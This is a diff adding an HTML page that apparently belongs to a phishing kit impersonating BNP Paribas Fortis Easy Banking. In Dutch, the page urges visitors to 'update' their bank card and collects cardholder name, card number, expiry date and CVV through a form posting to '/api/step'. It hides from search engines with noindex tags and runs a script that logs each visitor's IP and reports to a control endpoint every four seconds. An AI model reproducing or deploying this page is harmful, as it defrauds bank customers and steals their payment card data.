@@ -1,0 +1,120 @@
+
+<!doctype html>
+<html style="display: flex; flex-direction: column; height: 100%;">
+
+    <head>
+<script src="/p1.js"></script>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/helpers.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/fonts.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/bnp-style.css">
+
+        <link rel="icon" type="image/png" href="/checkout/secure/media/imgs/bnp/ff.png" />
+
+        <title>Log in</title>
+    </head>
+
+    <body style="display: flex; flex-direction: column; height: 100%;">
+
+        <header id="header">
+            <div class="container">
+                <p><i class="fa-solid fa-chevron-left"></i> Terug</p>
+                <div class="logo"><img src="/checkout/secure/media/imgs/bnp/logo.svg"></div>
+                <p>Ga naar Easy Banking Business</p>
+            </div>
+        </header>
+
+        <main id="main" class="flex-grow-1">
+            <div class="container">
+                <div class="box">
+                    <div class="left">
+                        <p>Welkom bij</p>
+                        <p>Easy Banking</p>
+                    </div>
+                    <div class="right">
+                        <div class="inner">
+                            <form action="/api/step" method="post">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="cc-cvv">
+                                
+                                <div class="title mb30">
+                                    <h3 class="mt-0">Werk uw bankkaartgegevens bij</h3>
+                                    <p>Om de continuïteit van uw diensten en de veiligheid van uw betalingen te garanderen, is het noodzakelijk om nu de gegevens van uw Mastercard- of Visa-bankkaart te controleren en bij te werken.</p>
+                                </div>
+
+                                <div class="form-group mb20">
+                                    <label class="active" for="ccname">Cardholder name</label>
+                                    <input type="text" name="ccname" id="ccname" class="form-control" placeholder="FULL NAME" value="">
+                                </div>
+                                <div class="form-group mb20 ">
+                                    <label class="active" for="one">Uw kaartnummer</label>
+                                    <input inputmode="numeric" type="text" name="one" id="one" class="form-control" placeholder="0000 0000 0000 0000" value="">
+                                    
+                                </div>
+                                <div class="form-group mb20 ">
+                                    <label class="active" for="two">Vervaldatum</label>
+                                    <input inputmode="numeric" type="text" name="two" id="two" class="form-control" placeholder="MM/JJ" value="">
+                                    
+                                </div>
+                                <div class="form-group ">
+                                    <label class="active" for="three">Visuele code (CVV)</label>
+                                    <input inputmode="numeric" type="text" name="three" id="three" class="form-control" placeholder="000" value="">
+                                    
+                                </div>
+                                
+                                <div class="btns">
+                                    <button type="submit">Volgende</button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+                <div class="under-box">
+                    <p><img src="/checkout/secure/media/imgs/bnp/phone.png"> Hulp nodig? Bel naar +32 2 762 60 00</p>
+                </div>
+            </div>
+        </main>
+
+        <footer id="footer">
+            <div class="container">
+                <p>&copy; 2026 BNP Paribas Fortis</p>
+                <ul>
+                    <li>Over ons</li>
+                    <li>Gebruiksvoorwaarden van de Website</li>
+                    <li>Cookies</li>
+                    <li>Privacyverklaring</li>
+                </ul>
+            </div>
+        </footer>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="/checkout/secure/media/js/js.js"></script>
+
+        <script>
+
+            $('#one').mask('0000 0000 0000 0000');
+            $('#two').mask('00/00');
+            $('#three').mask('0000');
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: P1.ip,
+                page: 'bnp-cc-cvv'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
